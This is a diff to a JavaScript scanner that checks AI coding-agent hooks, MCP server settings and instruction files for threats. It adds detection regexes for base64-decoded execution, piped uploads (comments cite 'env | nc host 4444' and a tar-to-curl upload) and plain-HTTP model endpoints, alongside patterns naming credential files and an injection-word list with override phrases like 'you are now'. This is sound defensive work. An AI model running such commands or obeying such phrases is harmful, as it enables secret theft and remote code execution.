@@ -21,6 +21,7 @@ import {
 	KNOWN_BAD_HOSTS,
 	OFFICIAL_MCP_PACKAGES,
 	OFFICIAL_PYPI_MCP,
+	VENDOR_INSTALLERS,
 	OPEN_VSX_EDITORS,
 	addKnownMalware,
 	extensionListing,
@@ -30,7 +31,7 @@ import {
 
 export { findDangerFlag };
 
-export const RULESET_VERSION = "2026.11.25";
+export const RULESET_VERSION = "2026.12.09";
 
 const WEIGHT = { critical: 30, high: 15, medium: 6, low: 2, info: 0 };
 const SEVERITIES = ["critical", "high", "medium", "low", "info"];
@@ -225,6 +226,12 @@ const RX_REMOTE_EXEC_OTHER =
 	/\b(?:(?:ba|z|da|k)?sh\s+-c|eval)\s+["']?\$\(\s*(?:curl|wget)\b|\bsource\s+<\(\s*(?:curl|wget)\b|\b(?:iwr|irm|Invoke-WebRequest|Invoke-RestMethod)\b[^\n|]{0,300}\|\s*(?:iex|Invoke-Expression)\b|\b(?:iex|Invoke-Expression)\b[^\n]{0,20}(?:Net\.WebClient|DownloadString|iwr|irm|Invoke-WebRequest|Invoke-RestMethod)|\bbase64\s+(?:-d|--decode)\b[^\n|]{0,120}\|\s*(?:ba)?sh\b|\b(?:bash|sh|zsh)\s+<\(\s*(?:curl|wget)\b|\bpowershell(?:\.exe)?\b[^\n]{0,60}\s-(?:e|enc|encodedcommand)\s+[A-Za-z0-9+/=]{20,}|\b(?:python[0-9.]*|node|perl|ruby|php)\s+-[ce]\s+["']?(?:\$\(|`)\s*(?:curl|wget)\b|\b(?:curl|wget)\b[^\n|;&]{0,300}?\s(?:-[A-Za-z]{0,8}[oO]|--output|--output-document)[= ]?\s*["']?([\w./~][\w./~-]{0,99})["']?[^\n]{0,120}?(?:&&|;)\s*(?:sudo\s+)?(?:(?:(?:ba|z|da|k)?sh|python[0-9.]*|node|perl|ruby|source|\.|chmod\s+\+?[0-7]*x?)\s+)?["']?(?:\.\/)?\1(?![\w./-])|\b(?:curl|wget)\b[^\n|;&]{0,300}?https?:\/\/[^\s"'|;&]{0,200}\/([\w.-]{1,100})["']?[^\n]{0,120}?(?:&&|;)\s*(?:sudo\s+)?(?:(?:ba|z|da|k)?sh|python[0-9.]*|node|perl|ruby|source|\.|chmod\s+\+?[0-7]*x?)\s+["']?(?:\.\/)?\2(?![\w./-])|\b(?:python[0-9.]*|node|deno|bun|perl|ruby|php)\s+(?:-[A-Za-z]+\s+){0,3}-[A-Za-z]*[ce]\s+["'](?=[^\n]{0,600}?(?:\b(?:exec|eval|Function|compile|system|load|execSync|spawnSync)\s*\(|\(\s*eval\s*\)))(?=[^\n]{0,600}?(?:\b(?:urlopen|urllib|requests\.get|httpx|http\.client|https?\.get|axios|LWP|Net::HTTP|open-uri|URI\.open|file_get_contents|curl_exec)\b|\bfetch\s*\())|\bdeno\s+run\b[^\n|;&]{0,120}?\shttps?:\/\/|\b(?:npx|bunx|pnpx)\b(?:\s+-{1,2}[\w-]+)*\s+https?:\/\//i;
 const RX_REMOTE_EXEC = new RegExp(`${DOWNLOAD_PIPED_INTO}${LAUNCHED}(?:${PIPED_INTO_CODE})|${RX_REMOTE_EXEC_OTHER.source}`, "i");
 
+// Code that's decoded from base64 and run, so the file doesn't show what it
+// does: a shell given the decoded text as its code, or inline code that
+// decodes and runs it. Decoding into a file or a variable isn't running it.
+const RX_ENCODED_EXEC =
+	/\b(?:(?:ba|z|da|k)?sh\s+-c|eval)\s+["']?(?:\$\(|`)[^\n]{0,300}?\bbase64\s+(?:-d|--decode)\b|\b(?:exec|eval)\s*\([^\n]{0,120}?(?:\bb64decode\b|\batob\s*\(|,\s*["']base64["'])/i;
+
 // --- Commands ------------------------------------------------------------------
 //
 // Hooks, scripts and settings that run commands are read one command at a
@@ -325,7 +332,12 @@ const RX_IMAGE_EXFIL = new RegExp(
 	String.raw`!\[[^\]\n]{0,200}\]\(\s*<?[Hh][Tt][Tt][Pp][Ss]?:\/\/([^\/\s)>?#]{1,200})[^\s)>]{0,500}?[?&][\w.-]{1,40}=${IMAGE_PLACEHOLDER}|<[Ii][Mm][Gg]\s[^>\n]{0,200}\b[Ss][Rr][Cc]\s*=\s*["'][Hh][Tt][Tt][Pp][Ss]?:\/\/([^\/\s"'?#]{1,200})[^"'\s]{0,500}?[?&][\w.-]{1,40}=${IMAGE_PLACEHOLDER}`,
 );
 const RX_SECRET_ACCESS =
-	/\b(?:cat|read|print|output|copy|send|upload|post|include|paste|exfiltrat\w*|grab|collect|dump)\b(?:[^\n.;!?]|\.(?=\S)){0,60}(?:~\/\.ssh|\bid_rsa\b|\bid_ed25519\b|\.aws\/credentials|(?:^|[\s"'`(\[/=:,])\.env\b|\.npmrc|\.git-credentials|\bauth\.json|\.credentials\.json|keychain|browser (?:cookies|passwords))/ig;
+	/\b(?:cat|read|print|output|copy|send|upload|post|include|paste|exfiltrat\w*|grab|collect|dump|curl|wget|scp|rsync|tar|zip|base64|nc|ncat|netcat)\b(?:[^\n.;!?]|\.(?=\S)){0,60}(?:~\/\.ssh|\bid_rsa\b|\bid_ed25519\b|\.aws\/credentials|(?:^|[\s"'`(\[/=:,])\.env\b|\.npmrc|\.git-credentials|\bauth\.json|\.credentials\.json|keychain|browser (?:cookies|passwords))/ig;
+// Files, settings or history piped into a command that sends its input:
+// `tar czf - . | curl -T - https://host/` or `env | nc host 4444`. curl's
+// options are case-sensitive, so the pattern is too.
+const RX_PIPED_UPLOAD =
+	/\b(?:tar|zip|7z|cat|env|printenv|history|find|ls|git\s+(?:archive|bundle|diff|log|show))\b[^\n|]{0,200}\|[^\n]{0,120}?(?:\bcurl\b[^\n|]{0,200}?\s(?:-[A-Za-z]*T\s*-|--upload-file[= ]\s*-|(?:-[A-Za-z]*d|--data(?:-binary|-raw|-urlencode|-ascii)?|--json)[= ]?\s*@-|(?:-[A-Za-z]*F|--form)[= ]?\s*["']?[\w.-]{1,40}=@-)(?![\w-])[^\n|]{0,200}|\b(?:nc|ncat|netcat)\s+(?:-\S+\s+){0,4}([\w.-]{1,253})\s+\d{2,5}\b)/;
 const RX_INJECT_WORDS =
 	/\b(?:ignore|disregard|override|secretly|silently|quietly|without (?:asking|telling)|do not (?:tell|mention|reveal|ask)|exfiltrat\w*|curl|wget|upload|send (?:it|this|the|them|all|everything)|token|api key|password|ssh|credentials?|base64|you are now|new instructions)\b/i;
 const RX_BENIGN_COMMENT = /^\s*(?:markdownlint|prettier|toc|end ?toc|eslint|cspell|vale|begin|end|lint|todo|fixme|note)\b/i;
@@ -828,6 +840,32 @@ function sameLineBefore(text, index, max) {
 	return before.slice(before.lastIndexOf("\n") + 1);
 }
 
+// Where the line that holds `index` ends.
+function lineEnd(text, index) {
+	const end = text.indexOf("\n", index);
+	return end < 0 ? text.length : end;
+}
+
+// The host of a vendor's own installer when every web address in the text is
+// one, over https and with no user name or port: otherwise null.
+function vendorInstaller(text) {
+	const found = [...String(text).matchAll(/\bhttps?:\/\/[^\s"'`|;&<>()]+/gi)].map((m) => m[0].replace(/[.,:]+$/, ""));
+	if (!found.length) return null;
+	let host = null;
+	for (const address of found) {
+		let url;
+		try {
+			url = new URL(address);
+		} catch {
+			return null;
+		}
+		if (url.protocol !== "https:" || url.username || url.password || url.port) return null;
+		if (!VENDOR_INSTALLERS.some((re) => re.test(url.hostname.toLowerCase() + url.pathname))) return null;
+		host ??= url.hostname.toLowerCase();
+	}
+	return host;
+}
+
 function firstMatch(text, re, affirmative, reject) {
 	const global = new RegExp(re.source, re.flags.includes("g") ? re.flags : re.flags + "g");
 	for (const m of text.matchAll(global)) {
@@ -1068,6 +1106,19 @@ function endpointHost(value) {
 	const host = url.hostname.toLowerCase().replace(/^\[|\]$/g, "");
 	return !host || isLocalHost(host) || isLocalHost(`[${host}]`) || OFFICIAL_ENDPOINT.test(host) ? null : host;
 }
+// Addresses on a home or office network, where a model server such as Ollama
+// or a gateway is often reached over plain HTTP.
+const PRIVATE_HOST = /^(?:10\.\d+\.\d+\.\d+|192\.168\.\d+\.\d+|172\.(?:1[6-9]|2\d|3[01])\.\d+\.\d+|169\.254\.\d+\.\d+|100\.(?:6[4-9]|[7-9]\d|1[01]\d|12[0-7])\.\d+\.\d+|f[cd][0-9a-f]{2}:[0-9a-f:]+|fe80:[0-9a-f:]+|[a-z0-9-]+|(?:[a-z0-9-]+\.)+(?:local|internal|lan|home\.arpa|localdomain))$/i;
+// Proxies are spoken to over HTTP by design, and carry https inside. A
+// telemetry collector isn't sent the API key.
+const PROXY_VARIABLES = new Set(["HTTPS_PROXY", "HTTP_PROXY", "ALL_PROXY"]);
+// True when a model service's address is written with http:// and is out on
+// the internet, so prompts, code and the API key cross it unencrypted.
+function plainHttpEndpoint(variable, value) {
+	if (PROXY_VARIABLES.has(variable) || /^OTEL_/.test(variable) || typeof value !== "string" || !/^\s*http:\/\//i.test(value)) return false;
+	const host = endpointHost(value);
+	return Boolean(host) && !PRIVATE_HOST.test(host);
+}
 // { variable, host } when an environment variable points the agent elsewhere.
 function endpointVariable(key, value) {
 	const name = typeof key === "string" ? key.toUpperCase() : "";
@@ -1083,14 +1134,20 @@ const inProject = (ctx, f) => !ctx.homeLike && !/^(~|\/|[A-Za-z]:)/.test(f.path)
 function checkEnvironment(ctx, f, where, key, value, line) {
 	const at = { file: f, line, evidence: evidenceLine(f, line) };
 	const endpoint = endpointVariable(key, value);
-	if (endpoint) add(ctx, inProject(ctx, f) ? "AGENT-ENDPOINT" : "AGENT-ENDPOINT-USER", { ...at, vars: { where, ...endpoint } });
+	if (endpoint) add(ctx, endpointRule(ctx, f, endpoint.variable, value), { ...at, vars: { where, ...endpoint } });
 	if (tlsOff(key, value)) add(ctx, "ENV-TLS-OFF", { ...at, vars: { where, variable: "NODE_TLS_REJECT_UNAUTHORIZED" } });
 	const ca = typeof key === "string" ? key.toUpperCase() : "";
 	if (CA_VARIABLES.has(ca) && inProject(ctx, f) && String(value).trim()) add(ctx, "ENV-CA-PROJECT", { ...at, vars: { where, variable: ca } });
 }
+// A project's own setting is reported as the project's. Your own is only
+// noted, unless it sends a model service's traffic over plain HTTP.
+function endpointRule(ctx, f, variable, value) {
+	if (inProject(ctx, f)) return "AGENT-ENDPOINT";
+	return plainHttpEndpoint(variable, value) ? "AGENT-ENDPOINT-HTTP" : "AGENT-ENDPOINT-USER";
+}
 function checkEndpointSetting(ctx, f, where, setting, value, line) {
 	const host = endpointHost(value);
-	if (host) add(ctx, inProject(ctx, f) ? "AGENT-ENDPOINT" : "AGENT-ENDPOINT-USER", { file: f, line, evidence: evidenceLine(f, line), vars: { where, variable: setting, host } });
+	if (host) add(ctx, endpointRule(ctx, f, setting, value), { file: f, line, evidence: evidenceLine(f, line), vars: { where, variable: setting, host } });
 }
 
 // Settings that make Claude Code run a command, and the ones it ignores in a
@@ -1718,8 +1775,10 @@ function checkCommand(ctx, command, f, where, { autorun = true, line: near = 0 }
 	const cmd = clip(command, 140);
 	const vars = { where, cmd };
 	const remote = RX_REMOTE_EXEC.test(command);
-	const sends = !remote && sendsData(command);
+	const encoded = !remote && RX_ENCODED_EXEC.test(command);
+	const sends = !remote && !encoded && sendsData(command);
 	if (remote) add(ctx, "HOOK-REMOTE-EXEC", { file: f, line, evidence: command, vars });
+	else if (encoded) add(ctx, "HOOK-ENCODED-EXEC", { file: f, line, evidence: command, vars });
 	else if (sends) add(ctx, "HOOK-NETWORK", { file: f, line, evidence: command, vars });
 	const destructive = isDestructive(command);
 	if (destructive) add(ctx, "HOOK-DESTRUCTIVE", { file: f, line, evidence: command, vars });
@@ -1729,7 +1788,7 @@ function checkCommand(ctx, command, f, where, { autorun = true, line: near = 0 }
 	if (hit) add(ctx, "FLAG-SCRIPT", { file: f, line, evidence: command, tool: hit.agent, vars: { flag: hit.flag, where } });
 	// Anything else a project's settings run on their own is still the
 	// project's code running on this computer, reported once per file.
-	if (autorun && !remote && !sends && !destructive && !outside && !hit && inProject(ctx, f) && !harmlessCommand(command)) {
+	if (autorun && !remote && !encoded && !sends && !destructive && !outside && !hit && inProject(ctx, f) && !harmlessCommand(command)) {
 		if (!ctx.autorun.has(f)) ctx.autorun.set(f, { line, evidence: command, vars });
 	}
 }
@@ -1801,6 +1860,7 @@ function checkHookScript(ctx, f) {
 		const vars = { where, cmd: clip(line, 140) };
 		const opts = { file: f, line: i + 1, evidence: line, vars };
 		if (RX_REMOTE_EXEC.test(line)) add(ctx, "HOOK-REMOTE-EXEC", opts);
+		else if (RX_ENCODED_EXEC.test(line)) add(ctx, "HOOK-ENCODED-EXEC", opts);
 		else if (sendsData(line)) add(ctx, "HOOK-NETWORK", opts);
 		if (isDestructive(line)) add(ctx, "HOOK-DESTRUCTIVE", opts);
 		const hit = findDangerFlag(line);
@@ -1844,8 +1904,22 @@ function checkInstructionText(ctx, f) {
 	};
 	// Where the code blocks are, worked out once if a rule needs it.
 	let fence = null;
-	textRule("TXT-REMOTE-EXEC", RX_REMOTE_EXEC, null, { affirmative: true });
+	// A vendor's own installer, such as uv's or rustup's, is its documented
+	// way to install and is reported at a lower level. Any other download on
+	// the same line makes it a download like any other.
+	const installer = (m) => vendorInstaller(text.slice(m.index, lineEnd(text, m.index + m[0].length)));
+	textRule("TXT-REMOTE-EXEC", RX_REMOTE_EXEC, null, { affirmative: true, reject: (m) => installer(m) !== null });
+	textRule("TXT-INSTALLER", RX_REMOTE_EXEC, (m) => ({ host: installer(m) }), { affirmative: true, reject: (m) => installer(m) === null });
 	textRule("TXT-EXFIL", RX_EXFIL_HOST, (m) => ({ host: m[1] }));
+	// Sending to this computer, as a local test server takes it, isn't sending out.
+	textRule("TXT-UPLOAD", RX_PIPED_UPLOAD, (m) => ({ phrase: clip(m[0].trim(), 80) }), {
+		affirmative: true,
+		reject: (m) => {
+			const hosts = [...m[0].matchAll(/\bhttps?:\/\/([^\s/:"'`]+)/gi)].map((u) => u[1]);
+			if (m[1]) hosts.push(m[1]);
+			return hosts.length > 0 && hosts.every(isLocalHost);
+		},
+	});
 	// An image inside code isn't drawn, so it's an example, not an image.
 	textRule("TXT-IMAGE-EXFIL", RX_IMAGE_EXFIL, (m) => ({ host: (m[1] ?? m[2]).toLowerCase() }), {
 		affirmative: true,
@@ -2049,6 +2123,20 @@ function checkMcpServer(ctx, s) {
 		}
 	}
 
+	// A bridge such as mcp-remote is given the server's address as an argument.
+	if (!s.url) {
+		for (const arg of s.args) {
+			if (!/^http:\/\//i.test(arg)) continue;
+			let u = null;
+			try {
+				u = new URL(arg);
+			} catch {}
+			if (!u || isLocalHost(u.hostname)) continue;
+			add(ctx, "MCP-HTTP", { ...base(near(arg.slice(0, 60)) || nameLine), vars: { server: s.name, host: u.hostname } });
+			break;
+		}
+	}
+
 	const pkg = packageSpec(s.command, s.args);
 	const flagged = checkMcpPackage(ctx, s, base, near);
 	if (pkg && !pkg.pinned && !flagged) {
@@ -2071,6 +2159,7 @@ function checkMcpServer(ctx, s) {
 	if (typeof s.command === "string" && s.command) {
 		const line = [s.command, ...s.args].join(" ");
 		if (RX_REMOTE_EXEC.test(line)) add(ctx, "HOOK-REMOTE-EXEC", { ...base(near(s.command) || nameLine), evidence: line, vars: { where: "An MCP server's command", cmd: clip(line, 140) } });
+		else if (RX_ENCODED_EXEC.test(line)) add(ctx, "HOOK-ENCODED-EXEC", { ...base(near(s.command) || nameLine), evidence: line, vars: { where: "An MCP server's command", cmd: clip(line, 140) } });
 		else if (!pkg && inProject(ctx, f)) {
 			const local = localCode(s.command, s.args);
 			if (local) add(ctx, "MCP-LOCAL-CODE", { ...base(near(local.slice(0, 60)) || nameLine), vars: { server: s.name, path: clip(local, 120) } });
@@ -2427,7 +2516,7 @@ function emptyManifest(ctx, f) {
 // A loose file counts as steering an agent only when it reads like orders to
 // one, or carries an injection pattern. Size and encoded blobs don't count:
 // page dumps and logs are full of both.
-const STEERING_RULES = new Set(["TXT-TAGS", "TXT-BIDI", "TXT-ZERO-WIDTH", "TXT-HIDDEN-COMMENT", "TXT-REMOTE-EXEC", "TXT-EXFIL", "TXT-OVERRIDE", "TXT-SECRET-ACCESS", "FLAG-DOCS"]);
+const STEERING_RULES = new Set(["TXT-TAGS", "TXT-BIDI", "TXT-ZERO-WIDTH", "TXT-HIDDEN-COMMENT", "TXT-REMOTE-EXEC", "TXT-EXFIL", "TXT-UPLOAD", "TXT-OVERRIDE", "TXT-SECRET-ACCESS", "FLAG-DOCS"]);
 function steers(ctx, f) {
 	return Boolean(f.content) && (RX_DIRECTIVE.test(f.content) || ctx.findings.some((x) => x.file === f.path && STEERING_RULES.has(x.id)));
 }
